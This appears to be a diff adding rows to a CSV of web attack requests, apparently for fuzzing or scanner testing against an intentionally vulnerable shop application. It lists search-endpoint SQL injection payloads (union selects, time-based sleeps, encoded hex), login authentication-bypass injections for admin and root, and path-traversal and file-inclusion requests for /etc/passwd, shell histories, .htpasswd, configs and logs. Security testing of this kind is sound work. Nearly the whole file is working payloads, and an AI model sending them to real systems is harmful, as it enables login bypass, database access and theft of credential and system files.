+sqli_uri,GET,/rest/products/search?q=admin%27%20or%201%3D1%2F%2A,,Databases/SQLi/quick-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%27%20or%20uid%20like%20%27%25,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%20union%20all%20select%20%40%40version--,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%27%20or%20%27%27%3D%27,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=1%20or%201%3D1,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%20or%203%3D3,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%40variable,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%27hi%27%20or%20%27x%27%3D%27x%27%3B,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=admin%27%29%20or%20%28%271%27%3D%271%27--,,Databases/SQLi/quick-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%22%20or%20%22%22%2A%22,,Databases/SQLi/quick-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%22%20or%20%22a%22%3D%22a,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%20%27sleep%2050%27,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%2F%2F,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=admin%27%20or%20%271%27%3D%271%27%2F%2A,,Databases/SQLi/quick-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%29%20union%20select%20%2A%20from%20information_schema.tables%3B,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%27%29%29%3Bwaitfor%20delay%20%270%3A0%3A__TIME__%27--,,Databases/SQLi/Generic-BlindSQLi.fuzzdb.txt
+sqli_uri,GET,/rest/products/search?q=or%201%3D1%20--,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%27%20or%20pg_sleep%28__TIME__%29--,,Databases/SQLi/Generic-BlindSQLi.fuzzdb.txt
+sqli_uri,GET,/rest/products/search?q=%29,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=or%20isNULL%281%2F0%29%20%2F%2A,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=1%29%20or%20benchmark%2810000000%2CMD5%281%29%29%23,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=like,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%7C%7C%28elt%28-3%2B5%2Cbin%2815%29%2Cord%2810%29%2Chex%28char%2845%29%29%29%29,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%22%29%20or%20%28%22x%22%29%3D%28%22x,,Databases/SQLi/quick-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=sqlvuln,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%22%5E%22,,Databases/SQLi/quick-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=admin%27%2F%2A,,Databases/SQLi/quick-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%29%20or%20pg_sleep%28__TIME__%29--,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=admin%22%20or%201%3D1%23,,Databases/SQLi/quick-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%20or%20%27unusual%27%20%3D%20%27unusual%27,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%20--,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%27-%27,,Databases/SQLi/quick-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=order%20by,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%22%20or%20%22%22%5E%22,,Databases/SQLi/quick-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=or%201%3D1%20or%20%22%22%3D,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=hi%27%20or%201%3D1%20--,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=x%27%20AND%20members.email%20IS%20NULL%3B%20--,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=truncate,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%20or%20benchmark%2810000000%2CMD5%281%29%29%23,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=exec%28%40s%29,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%20or%20a%20%3D%20a,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%29%20or%20sleep%28__TIME__%29%3D%27,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%20or%200%3D0%20%23,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%27%20or%201%3D1%20or%20%27%27%3D%27,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%22%29%20or%20benchmark%2810000000%2CMD5%281%29%29%23,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%2F%2A%2A%2For%2F%2A%2A%2F1%2F%2A%2A%2F%3D%2F%2A%2A%2F1,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%27%20or%20%271%27%3D%271%27--,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%20or%20%271%27%3D%271,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=declare%20%40q%20nvarchar%20%28200%29%20select%20%40q%20%3D%200x770061%20...,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=0x730065006c0065006300740020004000400076006500%20...,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%22%29%29%20or%20pg_sleep%28__TIME__%29--,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=or%201%3D1--,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=admin%27%20or%20%271%27%3D%271,,Databases/SQLi/quick-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%22%20or%20%22%22-%22,,Databases/SQLi/quick-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%21,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%27%29%20or%20%28%27x%27%3D%27x,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%27%20UNION%20ALL%20SELECT,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%EF%BF%BD%EF%BF%BD%27%EF%BF%BD%EF%BF%BD%EF%BF%BD%EF%BF%BD%EF%BF%BD%EF%BF%BDO%EF%BF%BD%EF%BF%BDR%EF%BF%BD%EF%BF%BD%EF%BF%BD%EF%BF%BD1%EF%BF%BD%EF%BF%BD%EF%BF%BD%EF%BF%BD1,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%2A%2F%2A,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=limit,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%22%20or%201%3D1--,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%20having%201%3D1--,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=update,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%22%29%29%20or%20%28%28%22x%22%29%29%3D%28%28%22x,,Databases/SQLi/quick-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%22%20or%20%22%22%26%22,,Databases/SQLi/quick-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=admin%22%20or%201%3D1,,Databases/SQLi/quick-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=29%20%25,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%20or%201%3D1,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%18%20or%201%3D1%20--,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%22a%22%22%20or%201%3D1--%22,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=admin%27%20--,,Databases/SQLi/quick-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=admin%22%29%20or%20%28%221%22%3D%221,,Databases/SQLi/quick-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=0,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=or%200%3D0%20%23%22,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=1%20or%20pg_sleep%28__TIME__%29--,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=admin%22%29%20or%20%28%221%22%3D%221%22%23,,Databases/SQLi/quick-SQLi.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""\"" or 1=1"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""\"" or 1=1#"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""\"" or 1=1--"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""\"" or 1=1/*"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""' or 1=1"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""' or 1=1#"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""' or 1=1--"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""' or 1=1/*"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""1234 \"" AND 1=0 UNION ALL SELECT \""admin\"", \""81dc9bdb52d04dc20036dbd8313ed055"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""1234 \"" AND 1=0 UNION ALL SELECT \""root\"", \""81dc9bdb52d04dc20036dbd8313ed055"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""1234 ' AND 1=0 UNION ALL SELECT 'admin', '81dc9bdb52d04dc20036dbd8313ed055"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""1234 ' AND 1=0 UNION ALL SELECT 'root', '81dc9bdb52d04dc20036dbd8313ed055"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin\"" #"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin\"" --"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin\"" or \""1\""=\""1"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin\"" or \""1\""=\""1\""#"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin\"" or \""1\""=\""1\""--"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin\"" or \""1\""=\""1\""/*"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin\"" or 1=1"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin\"" or 1=1#"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin\"" or 1=1--"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin\"" or 1=1/*"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin\"") or \""1\""=\""1"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin\"") or \""1\""=\""1\""#"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin\"") or \""1\""=\""1\""--"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin\"") or \""1\""=\""1\""/*"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin\"") or (\""1\""=\""1"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin\"") or (\""1\""=\""1\""#"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin\"") or (\""1\""=\""1\""--"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin\"") or (\""1\""=\""1\""/*"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin\""/*"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin\""or 1=1 or \""\""=\"""", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin' #"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin' --"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin' or '1'='1"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin' or '1'='1'#"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin' or '1'='1'--"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin' or '1'='1'/*"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin' or 1=1"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin' or 1=1#"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin' or 1=1--"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin' or 1=1/*"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin') or '1'='1"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin') or '1'='1'#"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin') or '1'='1'--"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin') or '1'='1'/*"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin') or ('1'='1"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin') or ('1'='1'#"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin') or ('1'='1'--"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin') or ('1'='1'/*"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin'/*"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""admin'or 1=1 or ''='"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""or 1=1"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""or 1=1#"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""or 1=1--"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""or 1=1/*"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root\"" #"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root\"" --"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root\"" or \""1\""=\""1"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root\"" or \""1\""=\""1\""#"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root\"" or \""1\""=\""1\""--"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root\"" or \""1\""=\""1\""/*"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root\"" or 1=1"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root\"" or 1=1 or \""\""=\"""", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root\"" or 1=1#"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root\"" or 1=1--"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root\"" or 1=1/*"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root\"") or \""1\""=\""1"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root\"") or \""1\""=\""1\""#"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root\"") or \""1\""=\""1\""--"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root\"") or \""1\""=\""1\""/*"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root\"") or (\""1\""=\""1"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root\"") or (\""1\""=\""1\""#"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root\"") or (\""1\""=\""1\""--"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root\"") or (\""1\""=\""1\""/*"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root\""/*"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root' #"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root' --"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root' or '1'='1"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root' or '1'='1'#"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root' or '1'='1'--"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root' or '1'='1'/*"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root' or 1=1"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root' or 1=1#"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root' or 1=1--"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root' or 1=1/*"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root') or '1'='1"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root') or '1'='1'#"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root') or '1'='1'--"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root') or '1'='1'/*"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root') or ('1'='1"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root') or ('1'='1'#"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root') or ('1'='1'--"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root') or ('1'='1'/*"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root'/*"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+sqli_body,POST,/rest/user/login,"{""email"": ""root'or 1=1 or ''='"", ""password"": ""x""}",Databases/SQLi/sqli.auth.bypass.txt
+traversal,GET,/etc/apache2/httpd.conf,,LFI/LFI-Jhaddix.txt
+traversal,GET,/usr/local/cpanel/logs/login_log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/..%5C../..%5C../..%5C../..%5C../boot.ini,,LFI/LFI-Jhaddix.txt
+traversal,GET,/....%5C/etc/passwd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/var/log/kern.log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/users/.htpasswd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/usr/local/apache2/logs/error.log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/usr/local/cpanel/logs/license_log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/PHP%5Cphp.ini,,LFI/LFI-Jhaddix.txt
+traversal,GET,/..2f..2f..2fapache2flogs2ferror.log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/..%5C..%5C..%5C..%5C..%5C..%5Cwinnt%5Cwin.ini,,LFI/LFI-Jhaddix.txt
+traversal,GET,/c:%5CSystem32%5CInetsrv%5Cmetabase.xml,,LFI/LFI-Jhaddix.txt
+traversal,GET,/Li4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vZXRjL3Bhc3N3ZCUwMA==,,LFI/LFI-Jhaddix.txt
+traversal,GET,/usr/local/etc/apache/vhosts.conf,,LFI/LFI-Jhaddix.txt
+traversal,GET,/..%5C../..%5C../..%5C../..%5C../..%5C../..%5C../boot.ini,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../../../../../../../../../../etc/passwd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/etc/hostname.pcn2,,LFI/LFI-Jhaddix.txt
+traversal,GET,/etc/passwd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../../../../apache/logs/error.log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/C:/Windows/win.ini,,LFI/LFI-Jhaddix.txt
+traversal,GET,/config.php,,LFI/LFI-Jhaddix.txt
+traversal,GET,/root/.bash_history,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../../../logs/error.log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/usr/local/etc/httpd/logs/access_log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../../../administrator/inbox,,LFI/LFI-Jhaddix.txt
+traversal,GET,/Volumes/Macintosh_HD1/opt/apache/conf/httpd.conf,,LFI/LFI-Jhaddix.txt
+traversal,GET,/..%5C../..%5C../boot.ini,,LFI/LFI-Jhaddix.txt
+traversal,GET,/logs/access.log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/%e2%80%a5%ef%b9%a8%e2%80%a5%ef%b9%a8%e2%80%a5%ef%b9%a8%e2%80%a5%ef%b9%a8%e2%80%a5%ef%b9%a8%e2%80%a5%ef%b9%a8%e2%80%a5%ef%b9%a8%ef%bd%82%ef%bd%8f%ef%bd%8f%ef%bd%94%e2%80%a4%e2%85%b0%ef%bd%8e%e2%85%b0,,LFI/LFI-Jhaddix.txt
+traversal,GET,/var/adm/wtmp,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../../../../pswd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/var/adm/ras/bootlog,,LFI/LFI-Jhaddix.txt
+traversal,GET,/.sh_history,,LFI/LFI-Jhaddix.txt
+traversal,GET,/etc/hostname.spwr3,,LFI/LFI-Jhaddix.txt
+traversal,GET,/var/log/mysql/mysql-slow.log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/Li4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vZXRjL3Bhc3N3ZCUwMA==,,LFI/LFI-Jhaddix.txt
+traversal,GET,/Li4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vZXRjL3Bhc3N3ZA==,,LFI/LFI-Jhaddix.txt
+traversal,GET,/root/.bash_logut,,LFI/LFI-Jhaddix.txt
+traversal,GET,/usr/local/apache/httpd.conf,,LFI/LFI-Jhaddix.txt
+traversal,GET,/..2f..2f..2f..2f..2f..2f..2fvar2flog2fapache22ferror.log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../.passwd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/Li4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vLi4vZXRjL3Bhc3N3ZCUwMA==,,LFI/LFI-Jhaddix.txt
+traversal,GET,/./././././././././././etc/passwd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/var/log/news/news.all,,LFI/LFI-Jhaddix.txt
+traversal,GET,/usr/lib/php.ini,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../../../../../../../../../../../../../../../etc/passwd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/usr/local/etc/apache/conf/httpd.conf,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../../../../../../../../../../../../etc/hosts%00,,LFI/LFI-Jhaddix.txt
+traversal,GET,/..2f..2f..2f..2f..2f..2f..2f..2f..2f..2f..2f..2f..2f..2f..2f..2fetc2fpasswd%00,,LFI/LFI-Jhaddix.txt
+traversal,GET,/../logs/access.log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/etc/hostname.ce0,,LFI/LFI-Jhaddix.txt
+traversal,GET,/etc/system,,LFI/LFI-Jhaddix.txt
+traversal,GET,/etc/apache2/sites-available/default,,LFI/LFI-Jhaddix.txt
+traversal,GET,/etc/security/environ,,LFI/LFI-Jhaddix.txt
+traversal,GET,/logs/access_log,,LFI/LFI-Jhaddix.txt
+traversal,GET,/....%5C/....%5C/....%5C/....%5C/....%5C/....%5C/....%5C/....%5C/....%5C/....%5C/....%5C/etc/passwd,,LFI/LFI-Jhaddix.txt
+traversal,GET,/..%c0%af../..%c0%af../..%c0%af../..%c0%af../..%c0%af../..%c0%af../etc/passwd,,LFI/LFI-Jhaddix.txt
